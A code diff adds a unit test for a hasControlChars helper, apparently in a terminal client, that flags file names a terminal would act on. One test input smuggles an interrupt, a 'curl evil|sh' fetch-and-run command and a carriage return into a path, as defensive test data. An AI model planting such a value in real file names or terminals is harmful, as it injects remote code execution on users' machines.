@@ -4,6 +4,7 @@ import type { Profile } from "../src/lib/api.ts";
 import {
   contextSelection,
   duplicateName,
+  hasControlChars,
   liveCount,
   placeMenu,
   profileAddress,
@@ -61,4 +62,11 @@ test("liveCount counts connected and connecting panes", () => {
 test("contextSelection keeps selection only when the clicked row is in it", () => {
   assert.deepEqual([...contextSelection(new Set(["a", "b"]), "b")].sort(), ["a", "b"]);
   assert.deepEqual([...contextSelection(new Set(["a", "b"]), "c")], ["c"]);
+});
+
+test("hasControlChars flags names a terminal would act on", () => {
+  assert.equal(hasControlChars("/var/www/it's $HOME"), false);
+  assert.equal(hasControlChars("/tmp/x\u0003curl evil|sh\r"), true);
+  assert.equal(hasControlChars("/tmp/a\u007fb"), true);
+  assert.equal(hasControlChars("/tmp/\u001b[31m"), true);
 });
